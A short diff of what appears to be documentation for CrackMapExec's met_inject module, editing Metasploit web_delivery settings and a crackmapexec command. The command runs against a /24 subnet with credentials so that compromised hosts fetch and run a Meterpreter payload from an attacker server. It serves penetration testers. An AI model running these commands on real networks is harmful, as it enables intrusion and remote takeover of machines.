@@ -70,7 +70,6 @@ The SRVHOST and SRVPORT variables are used for running the webserver to host the
 ```
 set SRVHOST 10.211.55
 set SRVPORT 8443
-set SSL true
 ```
 The `target` variable determines what type of script we're using. `2` is for PowerShell
 ```
@@ -103,7 +102,7 @@ msf exploit(web_delivery) > run -j
 
 - Then just run the ```met_inject``` module and specify the LHOST and LPORT values:
 ```
-#~ crackmapexec 192.168.10.0/24 -u username -p password -M metinject -o LHOST=192.168.10.3 LPORT=8443 RAND=eYEssEwv2D
+#~ crackmapexec 192.168.10.0/24 -u username -p password -M metinject -o SRVHOST=192.168.10.3 SRVPORT=8443 RAND=eYEssEwv2D SSL=http
 ```
 
 ![image](https://user-images.githubusercontent.com/5891788/80824508-dcb3e880-8bde-11ea-8b5c-5fd2cdbd7413.png)
